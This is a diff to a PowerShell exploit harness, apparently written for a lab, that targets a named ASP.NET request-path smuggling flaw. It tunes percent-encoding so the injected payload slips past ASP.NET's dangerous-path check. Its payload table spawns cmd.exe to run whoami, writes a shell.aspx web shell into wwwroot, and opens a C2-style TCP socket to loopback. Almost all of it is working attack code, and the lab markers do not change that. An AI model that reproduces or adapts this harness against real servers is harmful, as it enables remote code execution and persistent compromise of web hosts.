@@ -31,12 +31,22 @@ function V([string]$s) { return $LQ + $s + $RQ }
 # minimal PoC-style percent encoder: unreserved chars stay raw, space/# are
 # encoded, everything else (incl. all non-ASCII) becomes %XX UTF-8
 function Enc([string]$s) {
+  # PoC-faithful encoding (dinosn/CVE-2026-142748 poc.py): the cookieless
+  # rewrite + stale query pointer in aspnet_filter.dll work on the RAW request
+  # line, so the ASCII punctuation the public PoC sends raw (: , ) \ ') must
+  # stay raw here too. Only space, #, %, <, > are percent-encoded; non-ASCII
+  # (curly quotes U+201C/U+201D) becomes %XX UTF-8. Over-encoding (e.g. %3A for
+  # the smuggled colon) breaks the Request.Path collapse and ASP.NET answers
+  # 400 "potentially dangerous Request.Path (:)" before any page is compiled.
   $sb = New-Object System.Text.StringBuilder
   foreach ($ch in $s.ToCharArray()) {
     $cp = [int]$ch
-    if ($cp -lt 0x80 -and $ch -match '[A-Za-z0-9\-_.~]') { [void]$sb.Append($ch) }
-    elseif ($ch -eq ' ') { [void]$sb.Append('%20') }
+    if ($ch -eq ' ') { [void]$sb.Append('%20') }
     elseif ($ch -eq '#') { [void]$sb.Append('%23') }
+    elseif ($ch -eq '%') { [void]$sb.Append('%25') }
+    elseif ($ch -eq '<') { [void]$sb.Append('%3C') }
+    elseif ($ch -eq '>') { [void]$sb.Append('%3E') }
+    elseif ($cp -lt 0x80) { [void]$sb.Append($ch) }
     else {
       foreach ($b in [System.Text.Encoding]::UTF8.GetBytes([string]$ch)) { [void]$sb.Append('%' + $b.ToString('X2')) }
     }
@@ -44,7 +54,8 @@ function Enc([string]$s) {
   return $sb.ToString()
 }
 $payloads = @{
-  'b1-shell'   = @('System.Diagnostics.Process.Start(' + (V 'cmd.exe') + ',' + (V '/c echo SBOB-DEMO-b1> C:\sbob-lab\b1-shell.marker.txt') + ')')
+  'b1-shell'   = @('System.Diagnostics.Process.Start(' + (V 'cmd.exe') + ',' + (V '/c whoami') + ')',
+                   'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b1-shell.marker.txt') + ',' + (V 'SBOB-DEMO-b1 shell-spawn') + ')')
   'b2-webshell'= @('System.IO.File.WriteAllText(' + (V 'C:\inetpub\wwwroot\shell.aspx') + ',' + (V '<%-- SBOB-DEMO b2 watermark, loopback-only --%>') + ')',
                    'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b2-webshell.marker.txt') + ',' + (V 'SBOB-DEMO-b2') + ')')
   'b3-c2'      = @('Dim c=New System.Net.Sockets.TcpClient(' + (V '127.0.0.1') + ',8443):c.Close()',
